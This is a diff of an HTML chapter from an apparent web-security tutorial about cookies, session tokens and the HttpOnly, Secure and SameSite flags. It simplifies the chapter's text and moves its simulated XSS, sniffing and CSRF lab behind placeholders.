@@ -4,7 +4,7 @@
 <head>
     <meta charset="UTF-8" />
     <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-    <title>PSA Companion // Chapter 4: Cookies &amp; Session Management</title>
+    <title>PSA Companion // Chapter 4: Cookies and Staying Signed In</title>
     <!-- Tailwind CSS CDN -->
     <script src="https://cdn.tailwindcss.com"></script>
     <link rel="preconnect" href="https://fonts.googleapis.com">
@@ -90,11 +90,11 @@
                 </a>
 
                 <div class="flex items-center gap-2 text-xs font-mono text-slate-400">
-                    <span class="text-slate-600">/</span>
-                    <a href="learn-web-app-overview.html" class="hover:text-slate-200 transition-colors">
+                    <span class="text-slate-600 hidden sm:inline">/</span>
+                    <a href="learn-web-app-overview.html" class="hidden sm:inline hover:text-slate-200 transition-colors">
                         Web Fundamentals
                     </a>
-                    <span class="text-slate-600">/</span>
+                    <span class="text-slate-600 hidden sm:inline">/</span>
                     <span class="text-amber-400 font-mono font-medium hidden sm:inline">Chapter 4: Cookies &amp; Sessions</span>
                 </div>
             </div>
@@ -102,13 +102,13 @@
             <!-- Chapter Navigation Controls -->
             <div class="flex items-center gap-2">
                 <a href="learn-http-protocol.html" class="px-3 py-1.5 rounded-lg bg-slate-900 hover:bg-slate-800 text-slate-300 text-xs font-mono border border-slate-800 transition-colors flex items-center gap-1">
-                    <span>‹ Ch 3: HTTP</span>
+                    <span class="whitespace-nowrap"><span class="hidden sm:inline">‹ Ch 3: HTTP</span><span class="sm:hidden">‹ Ch 3</span></span>
                 </a>
-                <span class="px-2.5 py-1 rounded-md text-[11px] font-mono font-bold bg-amber-500/20 text-amber-300 border border-amber-500/30">
+                <span class="px-2.5 py-1 rounded-md text-[11px] font-mono font-bold whitespace-nowrap bg-amber-500/20 text-amber-300 border border-amber-500/30">
                     4 of 5
                 </span>
                 <a href="learn-security-headers.html" class="px-3 py-1.5 rounded-lg bg-slate-900 hover:bg-slate-800 text-slate-300 text-xs font-mono border border-slate-800 transition-colors flex items-center gap-1">
-                    <span>Ch 5: Headers ›</span>
+                    <span class="whitespace-nowrap"><span class="hidden sm:inline">Ch 5: Headers ›</span><span class="sm:hidden">Ch 5 ›</span></span>
                 </a>
             </div>
         </div>
@@ -119,541 +119,137 @@
 
         <!-- CHAPTER HERO SECTION -->
         <section class="space-y-4 text-center sm:text-left">
-            <div class="flex flex-wrap items-center justify-center sm:justify-start gap-2.5">
-                <span class="px-2.5 py-0.5 rounded text-[11px] font-mono font-bold uppercase tracking-wider bg-amber-500/15 text-amber-300 border border-amber-500/30">
-                    Chapter 04 · State &amp; Identity
-                </span>
-                <span class="px-2.5 py-0.5 rounded text-[11px] font-mono font-semibold uppercase tracking-wider bg-slate-900 border border-slate-700 text-slate-300">
-                    The Memory Layer
-                </span>
-                <span class="px-2.5 py-0.5 rounded text-[11px] font-mono font-bold uppercase tracking-wider bg-purple-500/15 text-purple-300 border border-purple-500/30">
-                    Interactive Cookie Lab
-                </span>
-            </div>
+            <div class="text-sm font-semibold text-amber-400">Chapter 4</div>
 
             <h1 class="text-3xl sm:text-5xl font-extrabold text-white tracking-tight leading-tight">
-                Cookies, Sessions &amp; State Management
+                Cookies and Staying Signed In
             </h1>
 
             <p class="text-base sm:text-lg text-slate-400 max-w-3xl leading-relaxed">
-                HTTP has zero native memory. Discover how the web solved this limitation with Cookies and Session Tokens. Learn how browsers receive tokens via <code>Set-Cookie</code>, store them in the client-side Cookie Jar, automatically re-attach them on future requests, and how security flags (<code>HttpOnly</code>, <code>Secure</code>, <code>SameSite</code>) defend against XSS and CSRF attacks.
+                HTTP forgets you after every request. Cookies are how websites remember who you are, and why attackers want to steal them.
             </p>
         </section>
 
         <!-- BYTE COMPANION GREETING -->
-        <section class="p-5 rounded-2xl bg-gradient-to-r from-amber-950/40 via-slate-900 to-rose-950/30 border border-amber-500/30 shadow-xl flex flex-col sm:flex-row items-center gap-5">
+        <section class="p-5 rounded-2xl bg-gradient-to-r from-amber-950/40 via-slate-900 to-slate-900 border border-amber-500/30 shadow-xl flex flex-col sm:flex-row items-center gap-5">
             <div id="byte-hero-host" class="shrink-0 flex items-center justify-center w-24 h-28">
                 <!-- Mounted dynamically from cyber-companion.js -->
             </div>
             <div class="space-y-1.5 text-center sm:text-left">
-                <div class="flex items-center justify-center sm:justify-start gap-2">
-                    <span class="text-xs font-mono font-bold uppercase tracking-wider text-amber-400">Byte // Field Guide:</span>
-                    <span class="px-2 py-0.5 rounded text-[10px] font-mono bg-amber-500/20 text-amber-300">Chapter 4 Companion</span>
-                </div>
-                <h3 class="text-base font-bold text-white">"Without cookies, you would have to type your password on every click!"</h3>
-                <p class="text-xs sm:text-sm text-slate-300 leading-relaxed">
-                    "Imagine having to re-authenticate every time you opened an email or put a book in your shopping cart. Cookies are the secret wristbands that keep you logged in across thousands of independent HTTP requests. I've built an interactive Cookie Jar simulator below where you can toggle security flags and test simulated cyber attacks in real time!"
+                <div class="text-sm font-semibold text-amber-400">Byte, your guide</div>
+                <div class="text-base font-bold text-white">Without cookies, you would type your password on every click!</div>
+                <p class="text-sm text-slate-300 leading-relaxed">
+                    A login cookie is like a wristband at a theme park: show it and you are let in. That is handy, and it is also why you must not let anyone copy it.
                 </p>
             </div>
         </section>
 
-        <!-- ================================================================= -->
-        <!-- SUB-PART 4.1: THE STATELESS DILEMMA & THE WRISTBAND MODEL         -->
-        <!-- ================================================================= -->
+        <!-- 4.1 -->
         <section class="p-6 sm:p-8 rounded-2xl bg-slate-900/90 border border-slate-800 shadow-xl space-y-6">
             <div class="flex items-center gap-3">
                 <span class="px-2.5 py-1 rounded-md text-xs font-mono font-bold bg-amber-500/15 text-amber-300 border border-amber-500/30">
                     4.1
                 </span>
                 <h2 class="text-lg sm:text-xl font-bold text-white tracking-tight">
-                    The Stateless Dilemma: Why the Web Invented Cookies
+                    Why Websites Need Cookies
                 </h2>
             </div>
 
-            <div class="space-y-4 text-sm text-slate-300 leading-relaxed">
-                <p>
-                    As we learned in Chapter 3, the HTTP protocol is completely <strong class="text-white">stateless</strong>. When a web server sends an HTTP response, it immediately closes the socket or flushes the buffer and forgets the client's identity.
-                </p>
+            <div data-theory="4.1"></div>
 
-                <!-- Comparison Cards -->
-                <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
-                    <div class="p-5 rounded-xl bg-slate-950 border border-rose-500/30 space-y-2">
-                        <div class="text-rose-400 font-mono font-bold text-xs uppercase flex items-center gap-1.5">
-                            <span>❌ The World Without Sessions</span>
-                        </div>
-                        <p class="text-xs text-slate-300 leading-relaxed">
-                            You log in at <code>/login</code> with your password. The server replies <code>200 OK</code>. Then you click <code>/inbox</code>. Because HTTP has no memory, the server has no idea you just logged in! It prompts you to enter your username and password again. Every single click requires re-authentication.
-                        </p>
-                    </div>
-
-                    <div class="p-5 rounded-xl bg-slate-950 border border-emerald-500/30 space-y-2">
-                        <div class="text-emerald-400 font-mono font-bold text-xs uppercase flex items-center gap-1.5">
-                            <span>✅ The World With Session Cookies</span>
-                        </div>
-                        <p class="text-xs text-slate-300 leading-relaxed">
-                            You log in once. The server generates a long, cryptographically random string (e.g. <code>sess_8a7d9f21</code>) and hands it to your browser via a <code>Set-Cookie</code> header. Your browser automatically attaches this token on every single upcoming request. You stay logged in seamlessly!
-                        </p>
-                    </div>
+            <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
+                <div class="p-4 rounded-xl bg-slate-950 border border-slate-800 space-y-1">
+                    <div class="text-rose-400 font-bold text-sm">Without cookies</div>
+                    <p class="text-slate-300 text-sm leading-relaxed">You sign in, then open your inbox. The server has already forgotten you and asks for your password again. And again on the next click.</p>
                 </div>
-
-                <!-- Everyday Analogy -->
-                <div class="p-4 rounded-xl bg-amber-950/20 border border-amber-500/30 flex items-start gap-3">
-                    <span class="text-xl">🎟️</span>
-                    <div class="space-y-1 text-xs">
-                        <strong class="text-amber-300 font-mono uppercase">The Amusement Park Wristband Analogy:</strong>
-                        <p class="text-slate-300 leading-relaxed">
-                            When you enter an amusement park, you show your government ID and pay at the front gate (authentication). Instead of making you show your ID at every single roller coaster, the guard fastens a waterproof, tamper-resistant wristband on your arm (the Session Cookie). Every ride operator simply glances at your wristband to let you onto the ride!
-                        </p>
-                    </div>
+                <div class="p-4 rounded-xl bg-slate-950 border border-slate-800 space-y-1">
+                    <div class="text-emerald-400 font-bold text-sm">With cookies</div>
+                    <p class="text-slate-300 text-sm leading-relaxed">You sign in once and the server gives your browser a random code. The browser shows that code on every later request, so the server knows it is you.</p>
                 </div>
             </div>
         </section>
 
-        <!-- ================================================================= -->
-        <!-- SUB-PART 4.2: MOTION GRAPHIC 4.1 — THE 4-STAGE COOKIE LIFECYCLE   -->
-        <!-- ================================================================= -->
+        <!-- 4.2 -->
         <section class="p-6 sm:p-8 rounded-2xl bg-slate-900/90 border border-slate-800 shadow-xl space-y-6">
-            <div class="flex items-center justify-between">
-                <div class="flex items-center gap-3">
-                    <span class="px-2.5 py-1 rounded-md text-xs font-mono font-bold bg-purple-500/15 text-purple-300 border border-purple-500/30">
-                        4.2
-                    </span>
-                    <div>
-                        <h2 class="text-lg sm:text-xl font-bold text-white tracking-tight">
-                            Motion Graphic 4.1: The 4-Stage Cookie Lifecycle &amp; Cookie Jar Engine
-                        </h2>
-                        <p class="text-xs text-slate-400">Step through how a session token is born, stored in client memory, and automatically attached to future requests</p>
-                    </div>
-                </div>
+            <div class="flex items-center gap-3">
+                <span class="px-2.5 py-1 rounded-md text-xs font-mono font-bold bg-amber-500/15 text-amber-300 border border-amber-500/30">
+                    4.2
+                </span>
+                <h2 class="text-lg sm:text-xl font-bold text-white tracking-tight">
+                    The Life of a Login Cookie
+                </h2>
             </div>
 
-            <!-- Lifecycle Container -->
-            <div class="p-6 rounded-xl bg-slate-950 border border-slate-800 space-y-6">
-                <!-- Visual Pipeline -->
-                <div class="grid grid-cols-1 md:grid-cols-3 gap-6 items-center">
-                    <!-- Client Browser & Cookie Jar -->
-                    <div id="cl-node-client" class="p-4 rounded-xl bg-slate-900 border-2 border-amber-500/60 shadow-lg shadow-amber-500/10 text-center space-y-2 transition-all">
-                        <div class="text-2xl animate-jar-glow">🍪</div>
-                        <div class="text-xs font-mono font-bold text-amber-300 uppercase">Browser Cookie Jar</div>
-                        <div class="text-[11px] text-slate-400 font-mono">Chrome Protected Storage</div>
-                        <div id="cl-client-state" class="px-2 py-1 rounded bg-slate-950 border border-slate-800 text-[10px] font-mono text-amber-400">
-                            Jar Empty (Guest)
-                        </div>
-                    </div>
+            <div data-theory="4.2"></div>
 
-                    <!-- Network Transmission Pipe -->
-                    <div id="cl-node-pipe" class="relative p-4 rounded-xl bg-slate-900 border-2 border-slate-700 text-center space-y-2 transition-all overflow-hidden">
-                        <div class="text-2xl">🌐</div>
-                        <div class="text-xs font-mono font-bold text-purple-300 uppercase">HTTP Transmission Wire</div>
-                        <div class="text-[11px] text-slate-400 font-mono">Request &bull; Response Headers</div>
-                        <div id="cl-pipe-state" class="px-2 py-1 rounded bg-slate-950 border border-slate-800 text-[10px] font-mono text-slate-400">
-                            Line Ready
-                        </div>
-                    </div>
-
-                    <!-- Server Session Store -->
-                    <div id="cl-node-server" class="p-4 rounded-xl bg-slate-900 border-2 border-slate-700 text-center space-y-2 transition-all">
-                        <div class="text-2xl">🖧</div>
-                        <div class="text-xs font-mono font-bold text-emerald-300 uppercase">Server Session Store</div>
-                        <div class="text-[11px] text-slate-400 font-mono">Redis / PostgreSQL Sessions</div>
-                        <div id="cl-server-state" class="px-2 py-1 rounded bg-slate-950 border border-slate-800 text-[10px] font-mono text-slate-400">
-                            Session Table Ready
-                        </div>
-                    </div>
-                </div>
-
-                <!-- Stage Explainer Card -->
-                <div class="p-4 rounded-xl bg-slate-900/90 border border-slate-800 space-y-2">
-                    <div class="flex items-center justify-between">
-                        <span id="cl-step-label" class="text-xs font-mono font-bold text-amber-400 uppercase">
-                            Stage 1 of 4: Initial Authentication Request (POST /login)
-                        </span>
-                        <span id="cl-step-badge" class="px-2 py-0.5 rounded text-[10px] font-mono bg-amber-500/20 text-amber-300">
-                            Outbound Request
-                        </span>
-                    </div>
-                    <p id="cl-step-desc" class="text-xs text-slate-300 leading-relaxed">
-                        The user enters their credentials (username &amp; password) into the login form and clicks submit. The browser issues an HTTP <code>POST /api/login</code> request containing the credentials. Notice: at this initial moment, the browser has no session cookie in its cookie jar.
-                    </p>
-                </div>
-
-                <!-- Wire Header Inspector Box -->
-                <div class="p-3 rounded-lg bg-slate-900 border border-slate-800 space-y-1 font-mono text-xs">
-                    <div class="text-[10px] text-slate-400 font-bold uppercase">Active Wire Packet Header Snapshot:</div>
-                    <pre id="cl-wire-headers" class="text-amber-300 leading-relaxed whitespace-pre font-mono overflow-x-auto p-2 rounded bg-slate-950 border border-slate-800"></pre>
-                </div>
-
-                <!-- Scrubber Controls -->
-                <div class="flex flex-wrap items-center justify-between gap-3 pt-2 border-t border-slate-800">
-                    <div class="flex items-center gap-2">
-                        <button onclick="stepCookieLifecycle(-1)" class="px-3 py-1.5 rounded-lg bg-slate-900 hover:bg-slate-800 border border-slate-700 text-slate-300 text-xs font-mono transition-colors">
-                            ‹ Previous
-                        </button>
-                        <button id="cl-btn-play" onclick="togglePlayCookieLifecycle()" class="px-4 py-1.5 rounded-lg bg-amber-600 hover:bg-amber-500 text-slate-950 font-mono font-bold text-xs transition-colors shadow-md shadow-amber-500/20">
-                            ▶ Auto Play
-                        </button>
-                        <button onclick="stepCookieLifecycle(1)" class="px-3 py-1.5 rounded-lg bg-slate-900 hover:bg-slate-800 border border-slate-700 text-slate-300 text-xs font-mono transition-colors">
-                            Next ›
-                        </button>
-                    </div>
-
-                    <!-- Step Indicators -->
-                    <div class="flex items-center gap-1.5 font-mono text-[11px]">
-                        <span class="text-slate-500">Stage:</span>
-                        <button onclick="setCookieLifecycleStep(0)" class="cl-step-indicator w-6 h-6 rounded bg-amber-500 text-slate-950 font-bold">1</button>
-                        <button onclick="setCookieLifecycleStep(1)" class="cl-step-indicator w-6 h-6 rounded bg-slate-800 text-slate-400 hover:text-white">2</button>
-                        <button onclick="setCookieLifecycleStep(2)" class="cl-step-indicator w-6 h-6 rounded bg-slate-800 text-slate-400 hover:text-white">3</button>
-                        <button onclick="setCookieLifecycleStep(3)" class="cl-step-indicator w-6 h-6 rounded bg-slate-800 text-slate-400 hover:text-white">4</button>
-                    </div>
-                </div>
+            <div class="space-y-3">
+                <div id="scene-cookie"></div>
             </div>
         </section>
 
-        <!-- ================================================================= -->
-        <!-- SUB-PART 4.3: INTERACTIVE LAB — COOKIE FLAGS & ATTACK DEFENSES    -->
-        <!-- ================================================================= -->
+        <!-- 4.3 -->
         <section class="p-6 sm:p-8 rounded-2xl bg-slate-900/90 border border-slate-800 shadow-xl space-y-6">
             <div class="flex items-center gap-3">
                 <span class="px-2.5 py-1 rounded-md text-xs font-mono font-bold bg-rose-500/15 text-rose-300 border border-rose-500/30">
                     4.3
                 </span>
-                <div>
-                    <h2 class="text-lg sm:text-xl font-bold text-white tracking-tight">
-                        Interactive Laboratory: Cookie Security Flags &amp; Threat Defenses
-                    </h2>
-                    <p class="text-xs text-slate-400">Configure security directives and launch simulated XSS and CSRF attacks to test browser defenses</p>
+                <h2 class="text-lg sm:text-xl font-bold text-white tracking-tight">
+                    Protecting Cookies
+                </h2>
+            </div>
+
+            <div data-theory="4.3"></div>
+
+            <div class="grid grid-cols-1 md:grid-cols-3 gap-3">
+                <div class="p-4 rounded-xl bg-slate-950 border border-slate-800 space-y-1">
+                    <div class="text-cyan-400 font-bold text-sm">HttpOnly</div>
+                    <p class="text-slate-300 text-sm leading-relaxed">Page scripts may not read the cookie. Helps against XSS.</p>
+                </div>
+                <div class="p-4 rounded-xl bg-slate-950 border border-slate-800 space-y-1">
+                    <div class="text-emerald-400 font-bold text-sm">Secure</div>
+                    <p class="text-slate-300 text-sm leading-relaxed">Only sent over https. Helps against sniffing.</p>
+                </div>
+                <div class="p-4 rounded-xl bg-slate-950 border border-slate-800 space-y-1">
+                    <div class="text-amber-400 font-bold text-sm">SameSite</div>
+                    <p class="text-slate-300 text-sm leading-relaxed">Limits sending it when another site starts the request. Helps against CSRF.</p>
                 </div>
             </div>
 
-            <!-- Conceptual Flag Reference Grid -->
-            <div class="grid grid-cols-1 md:grid-cols-3 gap-3 font-mono text-xs">
-                <!-- HttpOnly -->
-                <div class="p-4 rounded-xl bg-slate-950 border border-purple-500/30 space-y-1.5">
-                    <div class="flex items-center justify-between">
-                        <span class="text-purple-400 font-bold">HttpOnly</span>
-                        <span class="text-[10px] text-purple-300 bg-purple-500/20 px-1.5 py-0.5 rounded">XSS Defense</span>
-                    </div>
-                    <p class="text-slate-300 font-sans text-xs leading-relaxed">
-                        Blocks client-side scripts from reading the cookie via <code>document.cookie</code>. If an attacker injects malicious JavaScript (XSS), they cannot read or exfiltrate your session token!
-                    </p>
-                </div>
-
-                <!-- Secure -->
-                <div class="p-4 rounded-xl bg-slate-950 border border-cyan-500/30 space-y-1.5">
-                    <div class="flex items-center justify-between">
-                        <span class="text-cyan-400 font-bold">Secure</span>
-                        <span class="text-[10px] text-cyan-300 bg-cyan-500/20 px-1.5 py-0.5 rounded">HTTPS Only</span>
-                    </div>
-                    <p class="text-slate-300 font-sans text-xs leading-relaxed">
-                        Instructs the browser to <strong class="text-white">only transmit the cookie over TLS/HTTPS encrypted connections</strong>. Protects the cookie from being sniffed in cleartext over public Wi-Fi networks.
-                    </p>
-                </div>
-
-                <!-- SameSite -->
-                <div class="p-4 rounded-xl bg-slate-950 border border-emerald-500/30 space-y-1.5">
-                    <div class="flex items-center justify-between">
-                        <span class="text-emerald-400 font-bold">SameSite</span>
-                        <span class="text-[10px] text-emerald-300 bg-emerald-500/20 px-1.5 py-0.5 rounded">CSRF Defense</span>
-                    </div>
-                    <p class="text-slate-300 font-sans text-xs leading-relaxed">
-                        Controls whether the cookie is sent on cross-site requests. <code>Strict</code> (never cross-site), <code>Lax</code> (only top-level GET navigation), <code>None</code> (sent everywhere, requires Secure).
-                    </p>
-                </div>
-            </div>
-
-            <!-- GUIDED OBSERVATION BANNER FOR COOKIE LAB -->
-            <div class="p-4 rounded-xl bg-gradient-to-r from-amber-950/40 via-slate-900 to-rose-950/30 border border-amber-500/40 space-y-2">
-                <div class="flex items-center justify-between">
-                    <span class="text-xs font-mono font-bold text-amber-300 uppercase flex items-center gap-1.5">
-                        <span>👀 Observation Guide: How to Use this Security Laboratory</span>
-                    </span>
-                    <span class="px-2 py-0.5 rounded text-[10px] font-mono bg-amber-500/20 text-amber-300 font-bold">
-                        Interactive Attack Sandbox
-                    </span>
-                </div>
-                <div class="grid grid-cols-1 sm:grid-cols-3 gap-2.5 text-xs">
-                    <div class="p-2.5 rounded-lg bg-slate-950 border border-slate-800 space-y-1">
-                        <div class="text-[10px] font-mono font-bold text-purple-400 uppercase">1. Test HttpOnly (XSS):</div>
-                        <p class="text-slate-300 text-[11px] leading-relaxed">
-                            Click <strong>Test XSS Attack</strong>. While ENABLED, <code>document.cookie</code> evaluates to empty. Toggle to DISABLED and watch the token get hijacked!
-                        </p>
-                    </div>
-                    <div class="p-2.5 rounded-lg bg-slate-950 border border-slate-800 space-y-1">
-                        <div class="text-[10px] font-mono font-bold text-cyan-400 uppercase">2. Test Secure (WiFi Sniff):</div>
-                        <p class="text-slate-300 text-[11px] leading-relaxed">
-                            Click <strong>Test WiFi Sniffing</strong>. While ENABLED, the browser refuses to send cookies over cleartext HTTP. Toggle to DISABLED to see the token captured in Wireshark.
-                        </p>
-                    </div>
-                    <div class="p-2.5 rounded-lg bg-slate-950 border border-slate-800 space-y-1">
-                        <div class="text-[10px] font-mono font-bold text-rose-400 uppercase">3. Test SameSite (CSRF):</div>
-                        <p class="text-slate-300 text-[11px] leading-relaxed">
-                            Set <strong>Strict</strong> or <strong>Lax</strong> and click <strong>Test CSRF Link</strong>. Cross-site requests omit cookies. Switch to <strong>None</strong> to see unauthorized transfers succeed!
-                        </p>
-                    </div>
-                </div>
-            </div>
-
-            <!-- INTERACTIVE COOKIE BUILDER & ATTACK WORKBENCH -->
-            <div class="p-5 rounded-xl bg-slate-950 border border-slate-800 space-y-6">
-                <!-- Top Header -->
-                <div class="flex flex-wrap items-center justify-between gap-3 border-b border-slate-800 pb-3">
-                    <div>
-                        <h3 class="text-xs font-mono font-bold text-amber-400 uppercase tracking-wider">
-                            Cookie Configuration &amp; Defense Tester
-                        </h3>
-                        <p class="text-[11px] text-slate-400">Toggle cookie flags to observe how the browser protects the token against attacks</p>
-                    </div>
-                    <!-- Live Constructed Set-Cookie string -->
-                    <div class="text-[11px] font-mono text-cyan-300 px-2.5 py-1 rounded bg-slate-900 border border-slate-800">
-                        <span class="text-slate-500">Generated:</span> <code id="flag-live-header">Set-Cookie: session=sess_98fa21ca; Path=/; HttpOnly; Secure; SameSite=Lax</code>
-                    </div>
-                </div>
-
-                <!-- Flag Controls -->
-                <div class="grid grid-cols-1 sm:grid-cols-3 gap-4">
-                    <!-- HttpOnly Toggle -->
-                    <div class="p-3 rounded-lg bg-slate-900 border border-slate-800 space-y-2">
-                        <div class="flex items-center justify-between">
-                            <span class="text-xs font-mono font-bold text-slate-200">HttpOnly Flag:</span>
-                            <button id="toggle-httponly" onclick="toggleCookieFlag('httpOnly')" class="px-2.5 py-1 rounded font-mono text-xs font-bold bg-emerald-500 text-slate-950 transition-colors">
-                                ENABLED
-                            </button>
-                        </div>
-                        <p class="text-[11px] text-slate-400">Protects against document.cookie script access.</p>
-                    </div>
-
-                    <!-- Secure Toggle -->
-                    <div class="p-3 rounded-lg bg-slate-900 border border-slate-800 space-y-2">
-                        <div class="flex items-center justify-between">
-                            <span class="text-xs font-mono font-bold text-slate-200">Secure Flag:</span>
-                            <button id="toggle-secure" onclick="toggleCookieFlag('secure')" class="px-2.5 py-1 rounded font-mono text-xs font-bold bg-emerald-500 text-slate-950 transition-colors">
-                                ENABLED
-                            </button>
-                        </div>
-                        <p class="text-[11px] text-slate-400">Restricts cookie transmission to HTTPS only.</p>
-                    </div>
-
-                    <!-- SameSite Dropdown -->
-                    <div class="p-3 rounded-lg bg-slate-900 border border-slate-800 space-y-2">
-                        <div class="flex items-center justify-between">
-                            <span class="text-xs font-mono font-bold text-slate-200">SameSite Policy:</span>
-                            <select id="select-samesite" onchange="changeSameSite(this.value)" class="px-2 py-1 rounded bg-slate-950 border border-slate-700 text-xs font-mono font-bold text-amber-400">
-                                <option value="Lax" selected>Lax (Default)</option>
-                                <option value="Strict">Strict (Maximum)</option>
-                                <option value="None">None (Third-Party)</option>
-                            </select>
-                        </div>
-                        <p class="text-[11px] text-slate-400">Governs cross-origin request transmission.</p>
-                    </div>
-                </div>
-
-                <!-- ATTACK SIMULATION TRIGGER BUTTONS -->
-                <div class="space-y-3 pt-2">
-                    <span class="text-xs font-mono font-bold uppercase text-slate-300">Launch a Simulated Threat Against Your Cookie:</span>
-                    <div class="grid grid-cols-1 sm:grid-cols-3 gap-3 font-mono text-xs">
-                        <!-- Attack A: XSS -->
-                        <button onclick="launchAttackSim('xss')" class="p-3 rounded-xl bg-purple-950/40 hover:bg-purple-900/60 border border-purple-500/40 text-left transition-all space-y-1">
-                            <div class="font-bold text-purple-300 flex items-center justify-between">
-                                <span>1. Test XSS Attack</span>
-                                <span>💉</span>
-                            </div>
-                            <div class="text-[11px] text-slate-400 font-sans">Simulate malicious script reading document.cookie</div>
-                        </button>
-
-                        <!-- Attack B: Network Sniff -->
-                        <button onclick="launchAttackSim('sniff')" class="p-3 rounded-xl bg-cyan-950/40 hover:bg-cyan-900/60 border border-cyan-500/40 text-left transition-all space-y-1">
-                            <div class="font-bold text-cyan-300 flex items-center justify-between">
-                                <span>2. Test WiFi Sniffing</span>
-                                <span>📡</span>
-                            </div>
-                            <div class="text-[11px] text-slate-400 font-sans">Simulate eavesdropping over plain http:// coffee shop WiFi</div>
-                        </button>
-
-                        <!-- Attack C: CSRF -->
-                        <button onclick="launchAttackSim('csrf')" class="p-3 rounded-xl bg-rose-950/40 hover:bg-rose-900/60 border border-rose-500/40 text-left transition-all space-y-1">
-                            <div class="font-bold text-rose-300 flex items-center justify-between">
-                                <span>3. Test CSRF Link</span>
-                                <span>🎣</span>
-                            </div>
-                            <div class="text-[11px] text-slate-400 font-sans">Simulate attacker phishing site firing cross-site POST</div>
-                        </button>
-                    </div>
-                </div>
-
-                <!-- Simulation Outcome Display Box -->
-                <div id="attack-outcome-card" class="p-4 rounded-xl bg-slate-900 border border-slate-800 space-y-2">
-                    <div class="flex items-center justify-between border-b border-slate-800 pb-2">
-                        <span id="outcome-title" class="text-xs font-mono font-bold text-slate-300 uppercase">
-                            Laboratory Ready
-                        </span>
-                        <span id="outcome-badge" class="px-2 py-0.5 rounded text-[10px] font-mono bg-slate-800 text-slate-400">
-                            Awaiting Threat Test
-                        </span>
-                    </div>
-                    <div id="outcome-desc" class="text-xs text-slate-300 leading-relaxed font-sans">
-                        Select an attack vector above to observe how your configured flags protect or expose the session token.
-                    </div>
-                    <pre id="outcome-terminal" class="hidden p-2.5 rounded bg-slate-950 border border-slate-800 font-mono text-[11px] text-slate-300 overflow-x-auto whitespace-pre"></pre>
-                </div>
+            <div class="space-y-3 pt-4 border-t border-slate-800">
+                <h3 class="text-base font-bold text-white">Try It Yourself: Can the Attacker Get In?</h3>
+                <p class="text-sm text-slate-300 leading-relaxed">Pick an attack, choose the settings, then play the victim and watch the attacker's screen.</p>
+                <div id="cookie-attack-sim"></div>
             </div>
         </section>
 
-        <!-- ================================================================= -->
-        <!-- SUB-PART 4.4: ANATOMY OF SET-COOKIE & SESSION ATTRIBUTES          -->
-        <!-- ================================================================= -->
+        <!-- 4.4 -->
         <section class="p-6 sm:p-8 rounded-2xl bg-slate-900/90 border border-slate-800 shadow-xl space-y-6">
             <div class="flex items-center gap-3">
                 <span class="px-2.5 py-1 rounded-md text-xs font-mono font-bold bg-cyan-500/15 text-cyan-300 border border-cyan-500/30">
                     4.4
                 </span>
                 <h2 class="text-lg sm:text-xl font-bold text-white tracking-tight">
-                    Anatomy of the Set-Cookie Directive &amp; Scope Attributes
+                    Reading a Set-Cookie Line
                 </h2>
             </div>
 
-            <div class="space-y-4 text-sm text-slate-300 leading-relaxed">
-                <p>
-                    A server can include one or multiple <code>Set-Cookie</code> headers in any HTTP response. Here is the full RFC specification anatomy:
-                </p>
+            <div data-theory="4.4"></div>
 
-                <!-- Full Syntax Breakdown Card -->
-                <div class="p-4 rounded-xl bg-slate-950 border border-slate-800 font-mono text-xs space-y-2">
-                    <div class="text-cyan-400 font-bold">
-                        Set-Cookie: session=sess_98fa21ca; Domain=example.com; Path=/api; Max-Age=3600; Secure; HttpOnly; SameSite=Strict
-                    </div>
-                    <div class="grid grid-cols-1 sm:grid-cols-2 gap-2 pt-2 text-[11px]">
-                        <div class="p-2 rounded bg-slate-900 border border-slate-800">
-                            <strong class="text-amber-400">session=sess_98fa21ca:</strong> Name and opaque token value.
-                        </div>
-                        <div class="p-2 rounded bg-slate-900 border border-slate-800">
-                            <strong class="text-cyan-400">Domain=example.com:</strong> Dictates which hosts receive the cookie (including subdomains like <code>app.example.com</code>).
-                        </div>
-                        <div class="p-2 rounded bg-slate-900 border border-slate-800">
-                            <strong class="text-emerald-400">Path=/api:</strong> Restricts the cookie to only be transmitted when requesting paths starting with <code>/api</code>.
-                        </div>
-                        <div class="p-2 rounded bg-slate-900 border border-slate-800">
-                            <strong class="text-purple-400">Max-Age=3600 vs. Expires:</strong> Lifetime in seconds (3600 = 1 hour). If neither is set, it becomes a <strong>Session Cookie</strong> deleted when the browser closes.
-                        </div>
-                    </div>
-                </div>
+            <div class="space-y-3">
+                <h3 class="text-base font-bold text-white">Click a Piece to See What It Does</h3>
+                <div id="set-cookie-explorer"></div>
+            </div>
 
-                <!-- Session vs Persistent Cookies -->
-                <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
-                    <div class="p-4 rounded-xl bg-slate-950 border border-slate-800 space-y-1.5">
-                        <div class="text-amber-400 font-mono font-bold uppercase">⏳ Session Cookies (Transient)</div>
-                        <p class="text-slate-400 leading-relaxed">
-                            Stored only in the browser's temporary volatile RAM. The moment the user completely quits their browser application, the cookie is instantly wiped from existence.
-                        </p>
-                    </div>
-                    <div class="p-4 rounded-xl bg-slate-950 border border-slate-800 space-y-1.5">
-                        <div class="text-cyan-400 font-mono font-bold uppercase">💾 Persistent Cookies (Stored on Disk)</div>
-                        <p class="text-slate-400 leading-relaxed">
-                            Includes an explicit <code>Expires</code> or <code>Max-Age</code> timestamp. The browser writes the cookie to an encrypted database on the operating system drive (e.g. "Remember Me for 30 Days").
-                        </p>
-                    </div>
-                </div>
+            <div class="space-y-3 pt-4 border-t border-slate-800">
+                <h3 class="text-base font-bold text-white">Try It Yourself: The Cookie Jar</h3>
+                <p class="text-sm text-slate-300 leading-relaxed">This shop has set three cookies. See which ones are sent, and when they disappear.</p>
+                <div id="cookie-jar-sim"></div>
             </div>
         </section>
 
-        <!-- ================================================================= -->
-        <!-- SUB-PART 4.5: BYTE'S CHECKPOINT (4 QUESTIONS)                    -->
-        <!-- ================================================================= -->
-        <section class="p-6 sm:p-8 rounded-2xl bg-gradient-to-b from-slate-900 to-slate-950 border border-amber-500/40 shadow-xl space-y-6">
-            <div class="flex items-center justify-between">
-                <div class="flex items-center gap-3">
-                    <div id="byte-sec4-checkpoint-mascot" class="w-12 h-12 flex items-center justify-center shrink-0">
-                        <!-- Populated dynamically via cyber-companion.js -->
-                    </div>
-                    <div>
-                        <h3 class="text-lg font-bold text-white tracking-tight">
-                            Byte's Chapter 4 Checkpoint: Cookie &amp; Session Mastery
-                        </h3>
